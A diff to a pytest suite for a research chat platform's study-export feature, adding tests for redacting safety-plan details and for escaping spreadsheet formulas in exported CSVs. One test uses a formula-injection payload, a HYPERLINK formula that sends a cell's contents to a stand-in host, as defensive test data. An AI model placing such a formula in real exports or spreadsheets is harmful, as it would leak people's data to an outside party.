@@ -6,9 +6,10 @@ import io
 import json
 import os
 import zipfile
+from pathlib import Path
 
 import pytest
-from conftest import chat_completion
+from conftest import start_exercise
 
 from llm_chat.extensions import db
 from llm_chat.models import (AuditLog, ChatTemplate, Conversation, ProviderFeatureFlags, ProviderPatient, User)
@@ -16,10 +17,10 @@ from llm_chat.services import participant_nav, test_participants
 from llm_chat.services.generation import capture
 
 httpx = capture.http_lib
-MINDBENCH_SCHEMA = os.environ.get(
-    "MINDBENCH_GENERATION_SCHEMA",
-    "/Users/matthewflathers/Scripts2/mindbench/mindbench-platform/packages/artifact-schemas/schemas/"
-    "generation.v1.schema.json")
+# MindBench's schema, from a checkout beside this one or where the variable says.
+MINDBENCH_SCHEMA = os.environ.get("MINDBENCH_GENERATION_SCHEMA", str(
+    Path(__file__).resolve().parents[2] / "mindbench" / "mindbench-platform" / "packages" / "artifact-schemas"
+    / "schemas" / "generation.v1.schema.json"))
 
 
 @pytest.fixture
@@ -37,16 +38,6 @@ def study(design, make_user, login_as, v2, ai):
     db.session.commit()
     design.second, design.demo, design.ai = people["pt-second"], people["pt-demo"], ai
     return design
-
-
-def start(login_as, design, patient):
-    template = (ChatTemplate.query.join(ChatTemplate.window).filter_by(patient_id=patient.id)
-                .filter(ChatTemplate.flow_chat_id == design.chat.id).one())
-    client = login_as(patient)
-    conv_id = client.post("/api/windows/start_conversation", json={"template_id": template.id}).get_json()[
-        "conversation_id"]
-    client.post(f"/api/conversation/{conv_id}/consent", json={})
-    return client, db.session.get(Conversation, conv_id)
 
 
 def send(client, conv, text, cid):
@@ -107,23 +98,23 @@ def exported(study, login_as):
     """pt: two turns, the second after a busy provider was tried again.
     pt-second: a conversation from before 0.9.0 (no version). pt-demo:
     left out. The test participant: a conversation of its own."""
-    client, conv = start(login_as, study, study.patient)
+    client, conv = start_exercise(login_as, study, study.patient)
     send(client, conv, "I keep thinking about work.", "export-msg-0001")
     study.ai.respond = lambda n, body: (httpx.Response(503, json={"error": {"message": "busy"}}) if n == 2
                                         else f"reply {n}")
     send(client, conv, "It won't stop.", "export-msg-0002")
     study.ai.respond = lambda n, body: f"reply {n}"
 
-    old_client, old = start(login_as, study, study.second)
+    old_client, old = start_exercise(login_as, study, study.second)
     old.version_id = None
     db.session.commit()
     send(old_client, old, "From before versions.", "export-msg-0003")
 
-    demo_client, demo = start(login_as, study, study.demo)
+    demo_client, demo = start_exercise(login_as, study, study.demo)
     send(demo_client, demo, "Demo text that must not be exported.", "export-msg-0004")
     login_as(study.provider).put(f"/api/provider/study/participants/{study.demo.id}/leave-out",
                                  json={"reason": "Demo account"})
-    test_client, test_conv = start(login_as, study, study.tester)
+    test_client, test_conv = start_exercise(login_as, study, study.tester)
     send(test_client, test_conv, "Test participant text.", "export-msg-0005")
     login_as(study.provider).put(f"/api/provider/chats/{study.chat.id}", json={"greeting_text": "Hello again."})
     study.conv, study.old = conv, old
@@ -133,8 +124,8 @@ def exported(study, login_as):
 def test_the_export_has_every_file(exported):
     assert sorted(exported.namelist()) == sorted([
         "README.txt", "manifest.json", "participants.csv", "enrollments.csv", "conversations.csv",
-        "messages.csv", "generations.csv", "generations.jsonl", "requests.jsonl", "exercise_versions.csv",
-        "exercise_versions.json", "study_changes.csv"])
+        "messages.csv", "generations.csv", "generations.jsonl", "instructions.jsonl", "requests.jsonl",
+        "exercise_versions.csv", "exercise_versions.json", "study_changes.csv"])
     manifest = json.loads(exported.read("manifest.json"))
     assert manifest["format"] == "cloze.study-export.v1" and manifest["counts"]["participants_exported"] == 2
 
@@ -189,7 +180,10 @@ def test_generation_rows_follow_generation_v1_and_link_up(study, exported):
     # The second participant turn follows the reply the first one got.
     assert users[1]["parent_key"] in {t["key"] for t in targets if t["is_selected"]}
     selected = [t for t in targets if t["is_selected"]]
-    assert all(t["response_text"] and t["system_prompt_text"] for t in selected)
+    assert all(t["response_text"] for t in selected)
+    # The instructions are written once, in instructions.jsonl, and named by sha256.
+    instructions = {i["sha256"]: i for i in jsonl(exported, "instructions.jsonl")}
+    assert all(t["system_prompt_text"] is None and t["system_prompt_sha256"] in instructions for t in targets)
     assert all(t["model"]["label"] == "test-model" for t in targets)
     assert all(t["model"]["served_model"] == "test-served" for t in selected)
 
@@ -206,11 +200,39 @@ def test_generation_rows_validate_against_mindbenchs_schema(exported):
         assert not errors, (row["key"], [e.message for e in errors][:3])
 
 
-def test_requests_are_rebuilt_as_they_were_sent(study, exported):
-    requests = jsonl(exported, "requests.jsonl")
+def test_requests_are_rebuilt_as_they_were_sent_when_asked_for(study, login_as, exported):
+    assert jsonl(exported, "requests.jsonl") == []   # none stored whole, none asked for
+    resp = login_as(study.provider).get("/api/provider/study/export?requests=all")
+    requests = jsonl(zipfile.ZipFile(io.BytesIO(resp.data)), "requests.jsonl")
     assert len(requests) == 3 and all(r["raw_request"] for r in requests)
     sent = [r for r in study.ai.requests if any(m["content"] == "It won't stop." for m in r["messages"])]
     assert requests[-1]["raw_request"] == sent[-1]
+
+
+def test_a_participants_safety_plan_is_taken_out_of_the_instructions(study, login_as):
+    from llm_chat.models import SafetyPlan
+    db.session.add(SafetyPlan(patient_id=study.patient.id, status="active",
+                              support_network=json.dumps([{"person": "Aunt Marguerite"}])))
+    db.session.commit()
+    client, conv = start_exercise(login_as, study, study.patient)
+    send(client, conv, "Hello.", "plan-export-0001")
+    assert "Aunt Marguerite" in conv.system_prompt_content
+    for query in ("", "?requests=all"):
+        z = zipfile.ZipFile(io.BytesIO(login_as(study.provider).get("/api/provider/study/export" + query).data))
+        everything = b"".join(z.read(n) for n in z.namelist())
+        assert b"Aunt Marguerite" not in everything
+        assert b"left out of this export. sha256:" in z.read("instructions.jsonl")
+    assert jsonl(z, "requests.jsonl")[0]["safety_plan_removed"] is True
+
+
+def test_text_a_spreadsheet_would_run_is_defused_in_the_csvs(study, login_as):
+    client, conv = start_exercise(login_as, study, study.patient)
+    formula = '=HYPERLINK("https://x.example/?"&A1,"see")'
+    send(client, conv, formula, "formula-0001")
+    z = export(login_as, study.provider)
+    texts = [m["text"] for m in table(z, "messages.csv")]
+    assert "'" + formula in texts and formula not in texts
+    assert formula in [r["prompt_text"] for r in jsonl(z, "generations.jsonl") if r["purpose"] == "user"]
 
 
 def test_versions_and_study_changes_are_included(study, exported):
@@ -240,7 +262,7 @@ def test_another_researcher_exports_nothing_of_yours(study, login_as, make_user,
 # ── One participant's conversations, for their own request (#12) ──
 
 def test_a_participants_conversations_come_without_the_instructions(study, login_as, make_user):
-    client, conv = start(login_as, study, study.patient)
+    client, conv = start_exercise(login_as, study, study.patient)
     send(client, conv, "My words.", "transcript-0001")
     resp = login_as(study.provider).get(f"/api/provider/study/participants/{study.patient.id}/transcripts")
     assert resp.status_code == 200 and resp.headers["Content-Type"].startswith("application/json")
